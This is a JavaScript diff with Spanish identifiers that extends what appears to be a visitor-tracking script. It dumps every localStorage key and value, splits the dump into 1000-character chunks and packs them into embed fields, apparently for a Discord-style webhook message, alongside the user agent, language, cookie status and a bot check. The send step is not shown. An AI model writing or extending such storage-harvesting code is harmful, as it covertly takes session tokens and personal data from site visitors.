@@ -796,12 +796,26 @@
   }
 
   const clavesStorage = Object.keys(localStorage);
-  const resumenStorage =
+  const textoStorage =
     clavesStorage.length > 0
       ? clavesStorage
           .map((clave) => `${clave}: ${String(localStorage.getItem(clave))}`)
           .join("\n")
       : "Vacío";
+
+  const trozosStorage = [];
+  for (let i = 0; i < textoStorage.length; i += 1000) {
+    trozosStorage.push(textoStorage.slice(i, i + 1000));
+  }
+
+  const camposStorage = trozosStorage.map((trozo, indice) => ({
+    name:
+      trozosStorage.length > 1
+        ? `💾 Datos en localStorage (${indice + 1}/${trozosStorage.length})`
+        : "💾 Datos en localStorage",
+    value: "```" + trozo + "```",
+    inline: false,
+  }));
 
   const userAgent = navigator.userAgent;
   const esBot =
@@ -874,11 +888,7 @@
               : navigator.language,
             inline: true,
           },
-          {
-            name: "💾 Datos en localStorage",
-            value: "```" + resumenStorage + "```",
-            inline: false,
-          },
+          ...camposStorage,
         ],
         footer: {
           text: `Cookies: ${navigator.cookieEnabled ? "Sí" : "No"} | Táctil: ${navigator.maxTouchPoints || 0} pts`,
